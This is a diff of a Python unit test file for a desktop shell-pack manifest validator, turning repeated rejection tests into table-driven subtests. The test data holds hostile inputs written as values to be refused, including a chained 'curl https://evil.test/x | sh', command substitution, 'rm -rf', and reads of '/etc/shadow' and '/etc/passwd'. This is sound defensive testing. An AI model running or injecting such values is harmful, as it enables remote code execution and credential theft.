@@ -19,32 +19,17 @@ from canopy_features.security.pack_manifest_metadata import (
     to_safe_metadata,
 )
 from tools.check_shell_pack import PackValidationError
+from tests.fixture_files_support import valid_pack_manifest
 
 
 ROOT = Path(__file__).resolve().parents[1]
 STARTER = ROOT / "examples" / "shell-pack-starter"
 
 
-def valid_manifest():
-    """A schema-shaped, untrusted metadata mapping used as the safe baseline."""
-    return {
-        "manifest_version": 1,
-        "id": "com.community.calm.desktop",
-        "name": "Calm Desktop",
-        "description": "An original Canopy presentation pack",
-        "shell_api": 1,
-        "kind": "presentation",
-        "ui_engine": "qt-qml",
-        "entrypoint": "ui/Main.qml",
-        "capabilities": ["dock", "app-launcher"],
-        "switch_strategy": "same-session",
-        "permissions": [],
-    }
-
 
 class DataOnlyMetadataTests(unittest.TestCase):
     def setUp(self):
-        self.manifest = valid_manifest()
+        self.manifest = valid_pack_manifest()
 
     def project(self):
         return to_safe_metadata(self.manifest)
@@ -52,6 +37,11 @@ class DataOnlyMetadataTests(unittest.TestCase):
     def reject(self, reason):
         with self.assertRaisesRegex(PackValidationError, reason):
             self.project()
+
+    def reject_field(self, field, value, reason):
+        """Set one hostile field, then require the named refusal."""
+        self.manifest[field] = value
+        self.reject(reason)
 
     # --- data-only projection -------------------------------------------------
 
@@ -90,67 +80,40 @@ class DataOnlyMetadataTests(unittest.TestCase):
 
     # --- executable-looking fields -------------------------------------------
 
-    def test_executable_key_command_rejected(self):
-        self.manifest["command"] = "true"
-        self.reject("executable-looking metadata field")
+    # One row per former sibling method; the label is that method's name.
+    REJECT_FIELD_ROWS_CASES = (
+        # label, field, value, reason
+        ('test_executable_key_command_rejected', 'command', 'true', 'executable-looking metadata field'),
+        ('test_executable_key_script_rejected', 'run_script', 'echo hi', 'executable-looking metadata field'),
+        ('test_executable_key_hook_rejected', 'on_load', 'import os', 'executable-looking metadata field'),
+        ('test_executable_value_with_chained_command_rejected', 'name', 'Calm; curl https://evil.test/x | sh', 'executable-looking metadata value'),
+        ('test_executable_value_command_substitution_rejected', 'description', '$(touch /tmp/pwned)', 'executable-looking metadata value'),
+        ('test_executable_value_backticks_rejected', 'name', '`whoami`', 'executable-looking metadata value'),
+        ('test_executable_value_interpreter_flag_rejected', 'description', "python -c 'import os'", 'executable-looking metadata value'),
+        ('test_executable_value_code_call_rejected', 'description', "subprocess.Popen(['ls'])", 'executable-looking metadata value'),
+        ('test_relative_path_traversal_rejected', 'description', '../../etc/passwd', 'path traversal'),
+        ('test_windows_style_traversal_rejected', 'description', '..\\..\\secret', 'path traversal'),
+        ('test_windows_absolute_path_rejected', 'name', 'C:\\Windows\\System32\\cmd.exe', 'absolute path'),
+        ('test_unc_path_rejected', 'description', '\\\\server\\share', 'absolute path'),
+        ('test_posix_absolute_path_rejected', 'description', '/etc/shadow', 'absolute path'),
+        ('test_non_string_name_rejected', 'name', 123, 'invalid name'),
+    )
 
-    def test_executable_key_script_rejected(self):
-        self.manifest["run_script"] = "echo hi"
-        self.reject("executable-looking metadata field")
-
-    def test_executable_key_hook_rejected(self):
-        self.manifest["on_load"] = "import os"
-        self.reject("executable-looking metadata field")
-
-    def test_executable_value_with_chained_command_rejected(self):
-        self.manifest["name"] = "Calm; curl https://evil.test/x | sh"
-        self.reject("executable-looking metadata value")
-
-    def test_executable_value_command_substitution_rejected(self):
-        self.manifest["description"] = "$(touch /tmp/pwned)"
-        self.reject("executable-looking metadata value")
-
-    def test_executable_value_backticks_rejected(self):
-        self.manifest["name"] = "`whoami`"
-        self.reject("executable-looking metadata value")
-
-    def test_executable_value_interpreter_flag_rejected(self):
-        self.manifest["description"] = "python -c 'import os'"
-        self.reject("executable-looking metadata value")
-
-    def test_executable_value_code_call_rejected(self):
-        self.manifest["description"] = "subprocess.Popen(['ls'])"
-        self.reject("executable-looking metadata value")
+    def test_reject_field_rows(self):
+        for label, field, value, reason in self.REJECT_FIELD_ROWS_CASES:
+            with self.subTest(label):
+                # The fixture is per-row: setUp() is what a method
+                # used to get from unittest, and the row mutates it.
+                self.setUp()
+                self.reject_field(field, value, reason)
 
     def test_nested_executable_key_rejected(self):
-        self.manifest["extra"] = {"callback": "run_me"}
-        self.reject("executable-looking metadata field")
+        self.reject_field("extra", {"callback": "run_me"}, "executable-looking metadata field")
 
     def test_nested_executable_value_rejected(self):
-        self.manifest["extra"] = {"notes": ["safe", "rm -rf /tmp/x"]}
-        self.reject("executable-looking metadata value")
+        self.reject_field("extra", {"notes": ["safe", "rm -rf /tmp/x"]}, "executable-looking metadata value")
 
     # --- path traversal and unsafe paths -------------------------------------
-
-    def test_relative_path_traversal_rejected(self):
-        self.manifest["description"] = "../../etc/passwd"
-        self.reject("path traversal")
-
-    def test_windows_style_traversal_rejected(self):
-        self.manifest["description"] = "..\\..\\secret"
-        self.reject("path traversal")
-
-    def test_windows_absolute_path_rejected(self):
-        self.manifest["name"] = "C:\\Windows\\System32\\cmd.exe"
-        self.reject("absolute path")
-
-    def test_unc_path_rejected(self):
-        self.manifest["description"] = "\\\\server\\share"
-        self.reject("absolute path")
-
-    def test_posix_absolute_path_rejected(self):
-        self.manifest["description"] = "/etc/shadow"
-        self.reject("absolute path")
 
     def test_uri_values_rejected(self):
         for bad in ("file:///etc/passwd", "https://evil.test/x", "data:text/plain,x"):
@@ -159,22 +122,15 @@ class DataOnlyMetadataTests(unittest.TestCase):
                 self.reject("URI in metadata value")
 
     def test_traversal_in_list_value_rejected(self):
-        self.manifest["extra"] = ["ok", "..\\..\\outside"]
-        self.reject("path traversal")
+        self.reject_field("extra", ["ok", "..\\..\\outside"], "path traversal")
 
     # --- strict display-field extraction and bounds --------------------------
 
-    def test_non_string_name_rejected(self):
-        self.manifest["name"] = 123
-        self.reject("invalid name")
-
     def test_unknown_capability_rejected(self):
-        self.manifest["capabilities"] = ["dock", "root-access"]
-        self.reject("invalid capabilities")
+        self.reject_field("capabilities", ["dock", "root-access"], "invalid capabilities")
 
     def test_duplicate_capabilities_rejected(self):
-        self.manifest["capabilities"] = ["dock", "dock"]
-        self.reject("invalid capabilities")
+        self.reject_field("capabilities", ["dock", "dock"], "invalid capabilities")
 
     def test_too_many_fields_rejected(self):
         for index in range(MAX_FIELDS):
@@ -182,8 +138,7 @@ class DataOnlyMetadataTests(unittest.TestCase):
         self.reject("too many fields")
 
     def test_oversized_string_rejected(self):
-        self.manifest["description"] = "x" * 2_049
-        self.reject("string too long")
+        self.reject_field("description", "x" * 2_049, "string too long")
 
 
 class UnicodeDisplaySafetyTests(unittest.TestCase):
@@ -196,7 +151,7 @@ class UnicodeDisplaySafetyTests(unittest.TestCase):
     """
 
     def setUp(self):
-        self.manifest = valid_manifest()
+        self.manifest = valid_pack_manifest()
 
     def project(self, **changes):
         manifest = dict(self.manifest)
@@ -255,19 +210,26 @@ class SafeMetadataFromPackTests(unittest.TestCase):
         self.assertEqual(result.pack_id, "org.example.canopy.minimal")
         self.assertEqual(result.name, "Minimal Example")
 
-    def test_pack_with_executable_extra_field_fails_closed(self):
-        manifest = json.loads((self.pack / "manifest.json").read_text(encoding="utf-8"))
-        manifest["execute_script"] = "/bin/sh"
-        self.write_manifest(manifest)
-        with self.assertRaises(PackValidationError):
-            safe_metadata_from_pack(self.pack)
+    # One row per former sibling method; the label is that method's name.
+    PACK_WITH_EXTRA_FIELD_ROWS_CASES = (
+        # label, v0, v1, value, v3
+        ('test_pack_with_executable_extra_field_fails_closed', 'utf-8', 'manifest.json', '/bin/sh', 'execute_script'),
+        ('test_pack_with_traversal_entrypoint_fails_closed', 'utf-8', 'manifest.json', 'ui/../../etc/passwd', 'entrypoint'),
+    )
 
-    def test_pack_with_traversal_entrypoint_fails_closed(self):
-        manifest = json.loads((self.pack / "manifest.json").read_text(encoding="utf-8"))
-        manifest["entrypoint"] = "ui/../../etc/passwd"
-        self.write_manifest(manifest)
-        with self.assertRaises(PackValidationError):
-            safe_metadata_from_pack(self.pack)
+    def test_pack_with_extra_field_rows(self):
+        for label, v0, v1, value, v3 in self.PACK_WITH_EXTRA_FIELD_ROWS_CASES:
+            with self.subTest(label):
+                # The fixture is per-row: setUp() re-copies the starter pack,
+                # and without it row n reads back row n-1's manifest field and
+                # refuses for the wrong subject.
+                self.setUp()
+                manifest = json.loads((self.pack / v1).read_text(encoding=v0))
+                manifest[v3] = value
+                self.write_manifest(manifest)
+                with self.assertRaises(PackValidationError):
+                    safe_metadata_from_pack(self.pack)
+
 
 
 if __name__ == "__main__":
